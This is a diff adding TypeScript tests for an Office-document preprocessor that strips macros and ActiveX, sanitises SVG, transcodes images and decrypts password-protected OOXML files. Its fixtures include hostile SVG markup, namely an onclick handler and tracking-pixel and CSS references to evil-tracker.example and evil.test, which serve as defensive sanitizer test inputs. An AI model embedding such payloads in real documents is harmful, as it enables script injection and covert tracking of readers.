+  <rect x="10" y="10" width="80" height="40" fill="#2266cc" onclick="evil()"/>
+  <circle cx="150" cy="50" r="25" fill="#10b981"/>
+  <image href="https://evil-tracker.example/svg-pixel.png" width="1" height="1"/>
+  <image xlink:href="http://evil-tracker.example/svg-pixel-2.png" width="1" height="1"/>
+</svg>`;
+
+		const docmZip = zipSync({
+			"[Content_Types].xml": utf8Encoder.encode(contentTypesXml),
+			"word/document.xml": utf8Encoder.encode(documentXml),
+			"word/_rels/document.xml.rels": utf8Encoder.encode(documentRelsXml),
+			"word/vbaProject.bin": new Uint8Array([0xd0, 0xcf, 0x11, 0xe0, 1, 2, 3, 4]),
+			"word/customPayload.bin": new Uint8Array([9, 8, 7, 6]),
+			"word/vbaData.xml": utf8Encoder.encode("<vbaData/>"),
+			"word/activeX/activeX1.xml": utf8Encoder.encode("<ax:ocx/>"),
+			"word/activeX/activeX1.bin": new Uint8Array([5, 4, 3, 2]),
+			"word/media/diagram.svg": utf8Encoder.encode(maliciousPandocSvg),
+			"word/media/fallback.png": new Uint8Array([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]),
+		});
+
+		const result = await preprocessOoxmlPackage(docmZip, { format: "docm" });
+		expect(result.sanitizationReport.macrosStripped).toBe(true);
+		expect(result.sanitizationReport.activeXStripped).toBe(true);
+		expect(result.sanitizationReport.svgsSanitized).toBe(1);
+		expect(result.sanitizationReport.externalTrackingBlocked).toBeGreaterThanOrEqual(4);
+		expect(result.svgBlipsUpgradedCount).toBe(1);
+
+		const outEntries = unzipSync(result.data);
+		// Executable parts stripped
+		expect(outEntries["word/vbaProject.bin"]).toBeUndefined();
+		expect(outEntries["word/customPayload.bin"]).toBeUndefined();
+		expect(outEntries["word/vbaData.xml"]).toBeUndefined();
+		expect(outEntries["word/activeX/activeX1.xml"]).toBeUndefined();
+		expect(outEntries["word/activeX/activeX1.bin"]).toBeUndefined();
+
+		// Relationships sanitized: tracking pixels gone, user hyperlink kept
+		const outRels = utf8Decoder.decode(outEntries["word/_rels/document.xml.rels"]);
+		expect(outRels).not.toContain("vbaProject");
+		expect(outRels).not.toContain("customPayload");
+		expect(outRels).not.toContain("activeX1");
+		expect(outRels).not.toContain("evil-tracker.example");
+		expect(outRels).toContain("https://obsidian.md");
+		expect(outRels).toContain("media/diagram.svg");
+
+		// Content types cleaned and upgraded from macroEnabled
+		const outCt = utf8Decoder.decode(outEntries["[Content_Types].xml"]);
+		expect(outCt).not.toContain("vbaProject");
+		expect(outCt).not.toContain("vbaData");
+		expect(outCt).not.toContain("activeX");
+		expect(outCt).toContain(
+			"application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"
+		);
+
+		// SVG sanitized: malicious tags/handlers/external hrefs gone, shapes intact
+		const outSvg = utf8Decoder.decode(outEntries["word/media/diagram.svg"]);
+		expect(outSvg).not.toContain("<script");
+		expect(outSvg).not.toContain("foreignObject");
+		expect(outSvg).not.toContain("onload");
+		expect(outSvg).not.toContain("onclick");
+		expect(outSvg).not.toContain("evil-tracker.example");
+		expect(outSvg).toContain("<rect");
+		expect(outSvg).toContain("<circle");
+
+		const reparsedSvg = new DOMParser().parseFromString(outSvg, "image/svg+xml");
+		expect(reparsedSvg.getElementsByTagName("parsererror")).toHaveLength(0);
+
+		// <a:blip> upgraded to vector rIdSvg
+		const outDoc = utf8Decoder.decode(outEntries["word/document.xml"]);
+		expect(outDoc).toContain('<a:blip r:embed="rIdSvg"');
+	});
+
+	it("strips external CSS url() and protocol-relative hrefs inside standalone SVG", () => {
+		const svg = `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 50 50">
+  <style>@import url('https://evil.test/a.css'); .box { fill: url(//evil.test/grad.svg#g); }</style>
+  <rect class="box" width="50" height="50" style="background: url('http://evil.test/bg.png')"/>
+  <image href="//evil.test/pixel.png" width="1" height="1"/>
+</svg>`;
+		const { svg: clean, externalRefsBlocked } = sanitizeSvgWithReport(svg);
+		expect(externalRefsBlocked).toBeGreaterThanOrEqual(3);
+		expect(clean).not.toContain("evil.test");
+		expect(clean).toContain("<rect");
+	});
+});
+
+describe("TIFF Decoder, Pure-TS PNG Encoder & Embedded TIFF Transcoding", () => {
+	it("decodes single-page TIFF and encodes exact lossless RGBA PNG bytes", () => {
+		const width = 4;
+		const height = 3;
+		const rgba = new Uint8Array(width * height * 4);
+		for (let i = 0; i < width * height; i++) {
+			rgba[i * 4] = (i * 21) & 0xff;
+			rgba[i * 4 + 1] = (255 - i * 17) & 0xff;
+			rgba[i * 4 + 2] = (i * 37 + 10) & 0xff;
+			rgba[i * 4 + 3] = i % 2 === 0 ? 255 : 180;
+		}
+
+		const tiffBytes = new Uint8Array(UTIF.encodeImage(rgba, width, height));
+		const pages = decodeTiffPages(tiffBytes);
+		expect(pages).toHaveLength(1);
+		expect(pages[0]?.pageIndex).toBe(0);
+		expect(pages[0]?.width).toBe(width);
+		expect(pages[0]?.height).toBe(height);
+		expect(pages[0]?.dpiX).toBe(72);
+		expect(pages[0]?.dpiY).toBe(72);
+		expect(Array.from(pages[0]?.rgba ?? [])).toEqual(Array.from(rgba));
+
+		const pngBytes = rgbaToPngBytes(pages[0]!.rgba, width, height);
+		// PNG 8-byte signature
+		expect(Array.from(pngBytes.subarray(0, 8))).toEqual([
+			0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a,
+		]);
+
+		// Verify IHDR chunk
+		const view = new DataView(pngBytes.buffer, pngBytes.byteOffset, pngBytes.byteLength);
+		expect(view.getUint32(8, false)).toBe(13);
+		expect(utf8Decoder.decode(pngBytes.subarray(12, 16))).toBe("IHDR");
+		expect(view.getUint32(16, false)).toBe(width);
+		expect(view.getUint32(20, false)).toBe(height);
+		expect(pngBytes[24]).toBe(8); // bit depth
+		expect(pngBytes[25]).toBe(6); // RGBA color type
+
+		// Verify IDAT decompresses to exact original pixels
+		const idatOffset = 8 + (12 + 13);
+		const idatLen = view.getUint32(idatOffset, false);
+		expect(utf8Decoder.decode(pngBytes.subarray(idatOffset + 4, idatOffset + 8))).toBe("IDAT");
+		const compressedScanlines = pngBytes.subarray(idatOffset + 8, idatOffset + 8 + idatLen);
+		const decompressed = unzlibSync(compressedScanlines);
+		const rowBytes = width * 4;
+		for (let y = 0; y < height; y++) {
+			expect(decompressed[y * (rowBytes + 1)]).toBe(0);
+			const rowSlice = decompressed.subarray(
+				y * (rowBytes + 1) + 1,
+				y * (rowBytes + 1) + 1 + rowBytes
+			);
+			const expectedSlice = rgba.subarray(y * rowBytes, (y + 1) * rowBytes);
+			expect(Array.from(rowSlice)).toEqual(Array.from(expectedSlice));
+		}
+
+		// Verify tiffFirstPageToPng produces identical PNG bytes
+		expect(Array.from(tiffFirstPageToPng(tiffBytes))).toEqual(Array.from(pngBytes));
+	});
+
+	it("decodes multi-page TIFF buffers into distinct pages with exact pixels", () => {
+		const page0Rgba = new Uint8Array([
+			255, 0, 0, 255, 0, 255, 0, 255, 0, 0, 255, 255, 255, 255, 0, 255,
+		]);
+		const page1Rgba = new Uint8Array([
+			10, 20, 30, 255, 40, 50, 60, 255, 70, 80, 90, 255, 100, 110, 120, 255, 130, 140, 150, 255,
+			160, 170, 180, 255,
+		]);
+		const multiTiff = buildMultiPageTiff([
+			{ width: 2, height: 2, rgba: page0Rgba },
+			{ width: 3, height: 2, rgba: page1Rgba },
+		]);
+
+		const decoded = decodeTiffPages(multiTiff);
+		expect(decoded).toHaveLength(2);
+		expect(decoded[0]?.width).toBe(2);
+		expect(decoded[0]?.height).toBe(2);
+		expect(decoded[0]?.dpiX).toBe(150);
+		expect(Array.from(decoded[0]?.rgba ?? [])).toEqual(Array.from(page0Rgba));
+		expect(decoded[1]?.width).toBe(3);
+		expect(decoded[1]?.height).toBe(2);
+		expect(Array.from(decoded[1]?.rgba ?? [])).toEqual(Array.from(page1Rgba));
+	});
+
+	it("transcodes embedded .tiff inside synthetic .docx to valid .png and updates .rels and [Content_Types].xml", async () => {
+		const rgba = new Uint8Array([200, 100, 50, 255, 10, 20, 30, 255, 40, 50, 60, 255, 70, 80, 90, 255]);
+		const tiffBytes = new Uint8Array(UTIF.encodeImage(rgba, 2, 2));
+
+		const docxZip = zipSync({
+			"[Content_Types].xml": utf8Encoder.encode(`<?xml version="1.0" encoding="UTF-8"?>
+<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">
+  <Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>
+  <Default Extension="xml" ContentType="application/xml"/>
+  <Default Extension="tiff" ContentType="image/tiff"/>
+  <Override PartName="/word/media/scan.tiff" ContentType="image/tiff"/>
+</Types>`),
+			"word/document.xml": utf8Encoder.encode(`<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"/>`),
+			"word/_rels/document.xml.rels": utf8Encoder.encode(`<?xml version="1.0" encoding="UTF-8"?>
+<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">
+  <Relationship Id="rIdImg1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/image" Target="media/scan.tiff"/>
+</Relationships>`),
+			"word/media/scan.tiff": tiffBytes,
+		});
+
+		const result = await preprocessOoxmlPackage(docxZip, { format: "docx" });
+		expect(result.transcodedMedia).toEqual([
+			{
+				originalPath: "word/media/scan.tiff",
+				newPath: "word/media/scan.png",
+				sourceFormat: "tiff",
+				targetFormat: "png",
+			},
+		]);
+
+		const entries = unzipSync(result.data);
+		expect(entries["word/media/scan.tiff"]).toBeUndefined();
+		const png = entries["word/media/scan.png"];
+		expect(png).toBeDefined();
+		expect(Array.from(png!.subarray(0, 4))).toEqual([0x89, 0x50, 0x4e, 0x47]);
+
+		const rels = utf8Decoder.decode(entries["word/_rels/document.xml.rels"]);
+		expect(rels).toContain('Target="media/scan.png"');
+		expect(rels).not.toContain("scan.tiff");
+
+		const ct = utf8Decoder.decode(entries["[Content_Types].xml"]);
+		expect(ct).toContain('Extension="png"');
+		expect(ct).toContain('ContentType="image/png"');
+		expect(ct).toContain('PartName="/word/media/scan.png"');
+	});
+});
+
+describe("Metafile Decoder (.emf/.wmf/.emz/.wmz) & Raw DIB-to-BMP Header Restoration", () => {
+	it("decodes EMF, gzipped EMZ, WMF, and gzipped WMZ into sanitized SVG with accurate aspect ratio", () => {
+		// EMF with rclFrame = 5080 x 2540 (2" x 1" -> 192 x 96 px at 96 DPI)
+		const emf = buildMinimalValidEmf(200, 100, 5080, 2540);
+		const emfDims = parseEmfHeaderDimensions(emf);
+		expect(emfDims.width).toBe(192);
+		expect(emfDims.height).toBe(96);
+		expect(emfDims.mapMode).toBe(8);
+
+		const decodedEmf = decodeMetafileToSvg(emf, "emf");
+		expect(decodedEmf.isFallback).toBe(false);
+		expect(decodedEmf.format).toBe("emf");
+		expect(decodedEmf.width).toBe(192);
+		expect(decodedEmf.height).toBe(96);
+		expect(decodedEmf.svgString).toContain("<svg");
+		expect(decodedEmf.svgElement.tagName.toLowerCase()).toBe("svg");
+
+		// Gzipped EMZ round-trip
+		const emz = gzipSync(emf);
+		const decodedEmz = decodeMetafileToSvg(emz, "emz");
+		expect(decodedEmz.isFallback).toBe(false);
+		expect(decodedEmz.format).toBe("emf");
+		expect(decodedEmz.width).toBe(192);
+		expect(decodedEmz.height).toBe(96);
+
+		// Aldus Placeable WMF: 2880 x 1440 twips at 1440 units/inch -> 192 x 96 px
+		const wmf = buildMinimalValidPlaceableWmf(2880, 1440, 1440);
+		const wmfDims = parseWmfHeaderDimensions(wmf);
+		expect(wmfDims.width).toBe(192);
+		expect(wmfDims.height).toBe(96);
+
+		const wmz = gzipSync(wmf);
+		const decodedWmz = decodeMetafileToSvg(wmz, "wmz");
+		expect(decodedWmz.isFallback).toBe(false);
+		expect(decodedWmz.format).toBe("wmf");
+		expect(decodedWmz.width).toBe(192);
+		expect(decodedWmz.height).toBe(96);
+		expect(decodedWmz.svgString).toContain("<svg");
+
+		// Graceful fallback on corrupted metafile without throwing
+		const malformed = new Uint8Array([0x00, 0x01, 0x02, 0x03, 0xff]);
+		const fallback = decodeMetafileToSvg(malformed, "wmz");
+		expect(fallback.isFallback).toBe(true);
+		expect(fallback.svgString).toContain("<svg");
+		expect(fallback.svgBytes.byteLength).toBeGreaterThan(0);
+	});
+
+	it("transcodes embedded .emz and .dib inside synthetic .pptx updating ../media/ relative targets", async () => {
+		const emz = gzipSync(buildMinimalValidEmf(160, 80, 5080, 2540));
+		const rawDib = buildRawDibInfoHeader(4, 4, 24, 0);
+
+		const pptxZip = zipSync({
+			"[Content_Types].xml": utf8Encoder.encode(`<?xml version="1.0" encoding="UTF-8"?>
+<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">
+  <Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>
+  <Default Extension="xml" ContentType="application/xml"/>
+</Types>`),
+			"ppt/slides/slide1.xml": utf8Encoder.encode(`<p:sld xmlns:p="http://schemas.openxmlformats.org/presentationml/2006/main"/>`),
+			"ppt/slides/_rels/slide1.xml.rels": utf8Encoder.encode(`<?xml version="1.0" encoding="UTF-8"?>
+<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">
+  <Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/image" Target="../media/vector.emz"/>
+  <Relationship Id="rId2" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/image" Target="../media/bitmap.dib"/>
+</Relationships>`),
+			"ppt/media/vector.emz": emz,
+			"ppt/media/bitmap.dib": rawDib,
+		});
+
+		const result = await preprocessOoxmlPackage(pptxZip, { format: "pptx" });
+		const entries = unzipSync(result.data);
+		expect(entries["ppt/media/vector.emz"]).toBeUndefined();
+		expect(entries["ppt/media/vector.svg"]).toBeDefined();
+		expect(entries["ppt/media/bitmap.dib"]).toBeUndefined();
+		expect(entries["ppt/media/bitmap.bmp"]).toBeDefined();
+		expect(isBmpBuffer(entries["ppt/media/bitmap.bmp"]!)).toBe(true);
+
+		const slideRels = utf8Decoder.decode(entries["ppt/slides/_rels/slide1.xml.rels"]);
+		expect(slideRels).toContain('Target="../media/vector.svg"');
+		expect(slideRels).toContain('Target="../media/bitmap.bmp"');
+	});
+
+	it("restores valid 14-byte BITMAPFILEHEADER on raw DIBs and leaves existing BMPs untouched", () => {
+		// 24-bit BITMAPINFOHEADER (no palette): pixel offset = 14 + 40 = 54
+		const dib24 = buildRawDibInfoHeader(4, 2, 24, 0);
+		expect(isDibBuffer(dib24)).toBe(true);
+		expect(isBmpBuffer(dib24)).toBe(false);
+
+		const bmp24 = ensureBmpHeader(dib24);
+		expect(isBmpBuffer(bmp24)).toBe(true);
+		const view24 = new DataView(bmp24.buffer);
+		expect(bmp24[0]).toBe(0x42); // 'B'
+		expect(bmp24[1]).toBe(0x4d); // 'M'
+		expect(view24.getUint32(2, true)).toBe(14 + dib24.byteLength);
+		expect(view24.getUint32(10, true)).toBe(54);
+
+		// Calling ensureBmpHeader again on a valid BMP is a no-op
+		expect(ensureBmpHeader(bmp24)).toBe(bmp24);
+
+		// 8-bit indexed BITMAPINFOHEADER (256 palette entries): pixel offset = 14 + 40 + 1024 = 1078
+		const dib8 = buildRawDibInfoHeader(4, 4, 8, 256);
+		const bmp8 = ensureBmpHeader(dib8);
+		expect(new DataView(bmp8.buffer).getUint32(10, true)).toBe(1078);
+
+		// 4-bit BITMAPCOREHEADER (12 bytes + 16*3 = 48 bytes RGBTRIPLE palette): pixel offset = 14 + 12 + 48 = 74
+		const coreDib = new Uint8Array(12 + 48 + 8);
+		const coreView = new DataView(coreDib.buffer);
+		coreView.setUint32(0, 12, true);
+		coreView.setUint16(4, 4, true); // width
+		coreView.setUint16(6, 2, true); // height
+		coreView.setUint16(8, 1, true); // planes
+		coreView.setUint16(10, 4, true); // bitCount
+		const coreBmp = ensureBmpHeader(coreDib);
+		expect(isBmpBuffer(coreBmp)).toBe(true);
+		expect(new DataView(coreBmp.buffer).getUint32(10, true)).toBe(74);
+	});
+});
+
+describe("OOXML Encryption Detection & ECMA-376 Agile/Standard Decryption", () => {
+	it("detects and decrypts ECMA-376 Agile (AES-256 / SHA-512) OOXML packages via Web Crypto", async () => {
+		const originalDocx = zipSync({
+			"[Content_Types].xml": utf8Encoder.encode(
+				`<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"/>`
+			),
+			"word/document.xml": utf8Encoder.encode(
+				`<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body><w:p><w:r><w:t>Top Secret Content</w:t></w:r></w:p></w:body></w:document>`
+			),
+		});
+
+		const encryptedCfb = await buildAgileEncryptedCfb(originalDocx, "CorrectHorseBattery!");
+
+		const detection = detectOoxmlEncryption(encryptedCfb);
+		expect(detection.isEncrypted).toBe(true);
+		expect(detection.scheme).toBe("ooxml-agile");
+		expect(detection.decryptable).toBe(true);
+		expect(detection.cipherAlgorithm).toBe("AES");
+		expect(detection.hashAlgorithm).toBe("SHA-512");
+		expect(detection.keyBits).toBe(256);
+
+		expect(() => assertNotEncrypted(encryptedCfb, "docx")).toThrow(PasswordRequiredError);
+		await expect(preprocessOoxmlPackage(encryptedCfb, { format: "docx" })).rejects.toThrow(
+			PasswordRequiredError
+		);
+
+		// Wrong password throws PasswordRequiredError(reason="incorrect")
+		await expect(
+			decryptOoxmlPackage(encryptedCfb, "WrongPassword!", "docx")
+		).rejects.toMatchObject({
+			name: "PasswordRequiredError",
+			reason: "incorrect",
+		});
+
+		// Correct password recovers original ZIP byte-for-byte
+		const decrypted = await decryptOoxmlPackage(encryptedCfb, "CorrectHorseBattery!", "docx");
+		expect(Array.from(decrypted)).toEqual(Array.from(originalDocx));
+
+		// End-to-end preprocessOoxmlPackage with password unlocks and processes the package
+		const preprocessed = await preprocessOoxmlPackage(encryptedCfb, {
+			format: "docx",
+			password: "CorrectHorseBattery!",
+		});
+		expect(preprocessed.wasDecrypted).toBe(true);
+		const outEntries = unzipSync(preprocessed.data);
+		expect(utf8Decoder.decode(outEntries["word/document.xml"])).toContain("Top Secret Content");
+	});
+
+	it("decrypts multi-segment (> 4096 bytes) Agile AES-128 / SHA-256 OOXML packages across segment boundaries", async () => {
+		// Create a ZIP > 6 KB spanning multiple 4096-byte Agile segments.
+		const largePayload = new Uint8Array(6500);
+		for (let i = 0; i < largePayload.byteLength; i++) {
+			largePayload[i] = (i * 31 + 17) & 0xff;
+		}
+		const multiSegZip = zipSync(
+			{
+				"[Content_Types].xml": utf8Encoder.encode(
+					`<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"/>`
+				),
+				"word/media/blob.bin": largePayload,
+			},
+			{ level: 0 }
+		);
+		expect(multiSegZip.byteLength).toBeGreaterThan(6000);
+
+		const encrypted = await buildAgileEncryptedCfb(multiSegZip, "MultiSeg#128", {
+			spinCount: 50,
+			hashAlg: "SHA-256",
+			keyBits: 128,
+		});
+		const detection = detectOoxmlEncryption(encrypted);
+		expect(detection.scheme).toBe("ooxml-agile");
+		expect(detection.hashAlgorithm).toBe("SHA-256");
+		expect(detection.keyBits).toBe(128);
+
+		const decrypted = await decryptOoxmlPackage(encrypted, "MultiSeg#128", "docx");
+		expect(Array.from(decrypted)).toEqual(Array.from(multiSegZip));
+	});
+
+	it(
+		"detects and decrypts ECMA-376 Standard (AES-128 / SHA-1) OOXML packages via Web Crypto",
+		async () => {
+			const originalXlsx = zipSync({
+				"[Content_Types].xml": utf8Encoder.encode(
+					`<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"/>`
+				),
+				"xl/workbook.xml": utf8Encoder.encode(`<workbook><sheets/></workbook>`),
+			});
+
+			const encryptedCfb = await buildStandardEncryptedCfb(originalXlsx, "StandardPass#2026");
+
+			const detection = detectOoxmlEncryption(encryptedCfb);
+			expect(detection.isEncrypted).toBe(true);
+			expect(detection.scheme).toBe("ooxml-standard");
+			expect(detection.decryptable).toBe(true);
+			expect(detection.cipherAlgorithm).toBe("AES");
+			expect(detection.hashAlgorithm).toBe("SHA-1");
+			expect(detection.keyBits).toBe(128);
+
+			await expect(
+				decryptOoxmlPackage(encryptedCfb, "BadPass", "xlsx")
+			).rejects.toMatchObject({
+				name: "PasswordRequiredError",
+				reason: "incorrect",
+			});
+
+			const decrypted = await decryptOoxmlPackage(
+				encryptedCfb,
+				"StandardPass#2026",
+				"xlsx"
+			);
+			expect(Array.from(decrypted)).toEqual(Array.from(originalXlsx));
+		},
+		15_000
+	);
+
+	it("detects legacy Word/Excel/PPT and OOXML RC4 encryption flags and throws PasswordRequiredError", () => {
+		// Legacy Word binary with fEncrypted (0x0100) + fObfuscation (0x8000)
+		const wordFib = new Uint8Array(64);
+		new DataView(wordFib.buffer).setUint16(0x0a, 0x8100, true);
+		const docCfb = CFB.utils.cfb_new();
+		CFB.utils.cfb_add(docCfb, "/WordDocument", wordFib);
+		const docBytes = Uint8Array.from(CFB.write(docCfb, { type: "array" }) as number[]);
+
+		const docDetection = detectOfficeEncryption(docBytes);
+		expect(docDetection.isEncrypted).toBe(true);
+		expect(docDetection.scheme).toBe("legacy-word-encrypted");
+		expect(docDetection.cipherAlgorithm).toBe("XOR");
+		expect(() => assertNotEncrypted(docBytes, "doc")).toThrow(PasswordRequiredError);
+
+		// Legacy Excel BIFF8 with FILEPASS record (0x002F)
+		const xlsStream = new Uint8Array([
+			0x09, 0x08, 0x04, 0x00, 0x00, 0x06, 0x05, 0x00, // BOF
+			0x2f, 0x00, 0x02, 0x00, 0x01, 0x00, // FILEPASS (RC4)
+			0x0a, 0x00, 0x00, 0x00, // EOF
+		]);
+		const xlsCfb = CFB.utils.cfb_new();
+		CFB.utils.cfb_add(xlsCfb, "/Workbook", xlsStream);
+		const xlsBytes = Uint8Array.from(CFB.write(xlsCfb, { type: "array" }) as number[]);
+		const xlsDetection = detectOfficeEncryption(xlsBytes);
+		expect(xlsDetection.isEncrypted).toBe(true);
+		expect(xlsDetection.scheme).toBe("legacy-excel-encrypted");
+
+		// Legacy PPT Current User stream with encrypted headerToken (0xF3D1C4DF)
+		const pptUser = new Uint8Array(24);
+		new DataView(pptUser.buffer).setUint32(12, 0xf3d1c4df, true);
+		const pptCfb = CFB.utils.cfb_new();
+		CFB.utils.cfb_add(pptCfb, "/Current User", pptUser);
+		const pptBytes = Uint8Array.from(CFB.write(pptCfb, { type: "array" }) as number[]);
+		const pptDetection = detectOfficeEncryption(pptBytes);
+		expect(pptDetection.isEncrypted).toBe(true);
+		expect(pptDetection.scheme).toBe("legacy-ppt-encrypted");
+
+		// OOXML RC4 CryptoAPI (version 3.2, algId = 0x6801)
+		const rc4EncInfo = new Uint8Array(64);
+		const rc4View = new DataView(rc4EncInfo.buffer);
+		rc4View.setUint16(0, 3, true);
+		rc4View.setUint16(2, 2, true);
+		rc4View.setUint32(4, 0x04, true); // fCryptoAPI only (no fAES)
+		rc4View.setUint32(8, 32, true);
+		rc4View.setUint32(20, 0x00006801, true); // CALG_RC4
+		const rc4Cfb = CFB.utils.cfb_new();
+		CFB.utils.cfb_add(rc4Cfb, "/EncryptionInfo", rc4EncInfo);
+		CFB.utils.cfb_add(rc4Cfb, "/EncryptedPackage", new Uint8Array(32));
+		const rc4Bytes = Uint8Array.from(CFB.write(rc4Cfb, { type: "array" }) as number[]);
+		const rc4Detection = detectOoxmlEncryption(rc4Bytes);
+		expect(rc4Detection.isEncrypted).toBe(true);
+		expect(rc4Detection.scheme).toBe("ooxml-rc4");
+		expect(rc4Detection.decryptable).toBe(false);
+	});
+});
